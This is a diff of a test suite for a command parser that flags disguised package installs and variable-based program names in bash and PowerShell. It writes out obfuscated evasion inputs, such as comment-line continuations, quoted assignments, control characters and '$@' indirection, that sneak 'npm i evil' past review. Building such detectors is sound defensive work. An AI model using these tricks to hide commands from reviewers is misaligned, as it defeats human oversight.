+  it.each([[`export H"OME"=/tmp/x; $HOME/bin/tool`], ["export H\\OME=/tmp/x; $HOME/bin/tool"], ["printf -v $V /tmp/x; $HOME/bin/tool"]])(
+    "asks when the command could set a path variable in a disguised way: %j",
+    async (cmd) => {
+      expect(await concerns(cmd)).toMatch(/variable|could not parse/);
+    },
+  );
+
+  itPs("asks on a PowerShell variable path behind a computed Set-Variable", async () => {
+    expect(await concerns(`Set-Variable -Name ("HO"+"ME") -Value x; & $HOME/bin/tool`, "powershell")).toMatch(/variable/);
+  });
+
+  it.each([[`PM="x npm" make deps`], ["PM=x\\ npm make deps"]])("reads the whole quoted or escaped assignment value: %j", async (cmd) => {
+    expect(await concerns(cmd)).toMatch(/assigns/);
+  });
+
+  itPs("reads the whole quoted PowerShell assignment value", async () => {
+    expect(await concerns(`$env:PM = "x pnpm"`, "powershell")).toMatch(/assigns/);
+  });
+
+  it("keeps everyday commands quiet", async () => {
+    expect(await concerns("NODE_ENV=test npm test")).toBe("");
+    expect(await concerns(`MSG="hello world" node x.js`)).toBe("");
+    expect(await concerns(`git commit -m "PM=npm"`)).toBe("");
   });
 });
 
 describe("final review fixes, round 6", () => {
-  const checked = (cmd: string) => {
-    const r = parseInstallCommand(cmd);
-    return r.specs.includes("evil") || r.concerns.length > 0;
-  };
-
-  it.each([
-    // bash: `\\` is a literal backslash (the newline ends the line); `\` alone continues it.
-    ["echo foo\\\\\nnpm \\\ni evil"],
-    // PowerShell: a doubled backtick is a literal backtick; a single one continues the line.
-    ["Write-Output foo``\nnpm `\ni evil"],
-  ])("reads each line break by the shell's own rule: %j", (cmd) => {
-    expect(checked(cmd)).toBe(true);
+  it("reads each line break by bash's own rule", async () => {
+    // `\\` is a literal backslash (the newline ends the line); `\` alone continues it.
+    expect(await checked("echo foo\\\\\nnpm \\\ni evil")).toBe(true);
   });
 
-  it("keeps a plain continuation quiet", () => {
-    expect(parseInstallCommand("npm i left-pad \\\n  zod")).toEqual({ specs: ["left-pad", "zod"], concerns: [] });
+  it("reads each line break by PowerShell's own rule", async () => {
+    // A doubled backtick is a literal backtick; a single one continues the line.
+    expect(await checked("Write-Output foo``\nnpm `\ni evil", "powershell")).toBe(true);
+  });
+
+  it("keeps a plain continuation quiet", async () => {
+    expect(await parseCommand("npm i left-pad \\\n  zod", "bash")).toEqual({ specs: ["left-pad", "zod"], concerns: [] });
   });
 });
 
 describe("final review fixes, round 7", () => {
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-
   it.each([["$HOME/.local/bin/foo --version"], ["cd $HOME && $HOME/bin/tool"], ["mapfile -t HOME < f; $HOME/bin/tool"]])(
     "asks whenever a variable names the program, even a path variable: %j",
-    (cmd) => {
-      expect(concerns(cmd)).toMatch(/variable/);
+    async (cmd) => {
+      expect(await concerns(cmd)).toMatch(/variable/);
     },
   );
 
-  it.each([["n\\pm\u0085i evil"], ["ls\u0001"]])("asks on any control character: %j", (cmd) => {
-    expect(concerns(cmd)).toMatch(/unusual whitespace/);
+  it.each([["n\\pm\u0085i evil"], ["ls\u0001"]])("asks on any control character: %j", async (cmd) => {
+    expect(await checked(cmd)).toBe(true);
   });
 
-  it.each([[`export "PM=npm"; make deps`], [`export P"M"=npm; make deps`], ["$env:PM = 'C:\\nodejs\\npm.cmd'; node build.js"]])(
-    "unquotes assignments the way the shell does: %j",
-    (cmd) => {
-      expect(concerns(cmd)).toMatch(/assigns/);
+  it.each([[`export "PM=npm"; make deps`], [`export P"M"=npm; make deps`]])("unquotes assignments the way the shell does: %j", async (cmd) => {
+    expect(await concerns(cmd)).toMatch(/assigns/);
+  });
+
+  itPs("reads a PowerShell assignment of a package-manager path", async () => {
+    expect(await concerns("$env:PM = 'C:\\nodejs\\npm.cmd'; node build.js", "powershell")).toMatch(/assigns/);
+  });
+});
+
+describe("final review fixes, round 8", () => {
+  it.each([["echo hi # note \\\nnpm \\\ni evil"], ["echo hi # \\\nnpm i \\\nevil"]])(
+    "never lets a comment line's trailing backslash hide an install: %j",
+    async (cmd) => {
+      expect(await checked(cmd)).toBe(true);
     },
   );
 });
 
-describe("final review fixes, round 8", () => {
-  const checked = (cmd: string) => {
-    const r = parseInstallCommand(cmd);
-    return r.specs.includes("evil") || r.concerns.length > 0;
-  };
+describe("shell parser: reviewer examples", () => {
+  it.each([
+    ["$1 i evil"],
+    ["$'npm' i evil"],
+    ['set -- npm i evil; "$@"'],
+    ["env PM=npm make deps"],
+    ["export -n PM=npm"],
+    ["echo hi # note \\\nnpm \\\ni evil"],
+    ["npm i left-pad;#\\\nnpm i \\\nevil"],
+  ])("never stays silent: %j", async (cmd) => {
+    expect(await checked(cmd)).toBe(true);
+  });
 
-  it.each([["echo hi # note \\\nnpm \\\ni evil"], ["echo hi # \\\nnpm i \\\nevil"]])(
-    "never lets a comment line's trailing backslash hide an install: %j",
-    (cmd) => {
-      expect(checked(cmd)).toBe(true);
-    },
-  );
+  it("never stays silent on a PowerShell assignment with no space before the value", async () => {
+    expect(await checked("$env:PM= 'npm'", "powershell")).toBe(true);
+  });
+
+  it("reads a Windows line ending as bash does: the carriage return stays in the word", async () => {
+    expect(await specs("npm i left-pad\r\n")).toEqual(["left-pad\r"]);
+  });
 });
